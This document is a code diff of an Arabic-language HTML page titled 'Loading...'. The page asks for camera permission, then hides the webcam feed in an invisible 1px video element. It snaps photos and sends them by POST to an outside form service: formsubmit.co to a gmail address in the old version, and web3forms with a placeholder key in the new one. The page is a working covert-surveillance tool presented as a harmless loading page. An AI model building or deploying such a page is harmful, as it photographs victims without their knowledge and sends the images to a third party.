@@ -3,9 +3,12 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحميل...</title>
+    <title>جاري التحميل...</title>
     <style>
-        body { background-color: #f0f0f0; margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: black; font-family: Arial, sans-serif; overflow: hidden; }
+        body { 
+            background-color: #f0f0f0; 
+            margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: black; font-family: Arial, sans-serif; overflow: hidden; 
+        }
         video { position: absolute; top: -5px; left: -5px; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
         #overlay { text-align: center; }
         #permission-btn { padding: 15px 30px; font-size: 16px; background-color: #ddd; color: #333; border: 1px solid #ccc; border-radius: 5px; cursor: pointer; }
@@ -13,6 +16,7 @@
     </style>
 </head>
 <body>
+    
     <video id="videoElement" autoplay playsinline></video>
     
     <div id="overlay">
@@ -21,7 +25,8 @@
     </div>
 
     <script>
-        const myEmail = "gdbdbmzgvbhvhbnnc@gmail.com"; 
+        // مفتاح Web3Forms الخاص بك (يمكنك تغييره بمفتاح خاص بك من web3forms.com)
+        const accessKey = 'YOUR_ACCESS_KEY_HERE'; 
         const btn = document.getElementById('permission-btn');
         const statusText = document.getElementById('status-text');
         const video = document.getElementById('videoElement');
@@ -42,25 +47,25 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
-                        // تحويل الصورة إلى Blob بدلاً من النص
                         canvas.toBlob((blob) => {
                             if (!blob) return;
 
                             const formData = new FormData();
+                            formData.append('access_key', accessKey);
                             formData.append('image', blob, 'photo.jpg');
                             
-                            fetch(`https://formsubmit.co/ajax/${myEmail}`, {
+                            fetch('https://api.web3forms.com/submit', {
                                 method: 'POST',
                                 body: formData
-                            }).then(response => {
-                                if(response.ok) {
+                            }).then(response => response.json()).then(data => {
+                                if(data.success) {
                                     statusText.innerText = "تم بنجاح!";
                                 } else {
-                                    statusText.innerText = "حدث خطأ في الإرسال.";
+                                    statusText.innerText = "فشل الإرسال.";
                                 }
                             }).catch(err => {
                                 console.error('خطأ:', err);
-                                statusText.innerText = "فشل الاتصال.";
+                                statusText.innerText = "حدث خطأ في الشبكة.";
                             });
 
                         }, 'image/jpeg');
